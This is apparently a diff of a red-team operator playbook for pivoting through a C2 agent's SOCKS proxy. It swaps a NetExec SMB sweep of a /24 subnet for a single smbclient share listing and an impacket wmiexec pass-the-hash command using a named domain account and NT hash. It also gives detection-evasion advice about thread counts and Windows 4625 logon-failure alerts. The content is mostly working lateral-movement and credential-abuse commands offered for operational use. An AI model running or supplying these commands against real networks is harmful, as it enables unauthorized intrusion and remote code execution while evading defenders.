@@ -189,12 +189,12 @@ sleep 0
 socks start 1080
 # SOCKS4/5 on teamserver/client via this agent. Operator tools → 127.0.0.1:1080.
 
-# --- operator box (≤4 threads through SOCKS) ---
-proxychains -q nxc smb 10.40.19.0/24 -u 'CORP\elena.rossi' -p 'REDACTED' --shares
-# Soft share enum through pivot. Keep thread count low or Beacon proxy flakes.
+# --- operator box (≤4 threads). No CME/nxc. Full put/get/exec: adaptix-c2-socks-remote.md ---
+proxychains -q smbclient //10.40.19.90/C$ -U 'CORP\elena.rossi%REDACTED' -c 'ls'
+# One-shot share list. Spray /24 through SOCKS = Beacon flake + 4625 spray.
 
-proxychains -q nxc smb 10.40.19.90 -u 'CORP\elena.rossi' -H 'aad3b435b51404eeaad3b435b51404ee:fc525c9683e8fe067095ba2ddc1c1666' --shares
-# PtH only when you actually have an NT hash from dump — not blind -H fantasy.
+proxychains -q wmiexec.py -hashes :fc525c9683e8fe067095ba2ddc1c1666 'CORP/elena.rossi@10.40.19.90' whoami
+# Single command via WMI. PtH only with a real NT hash.
 
 # --- back on Beacon ---
 nbtscan 10.40.19.0/24
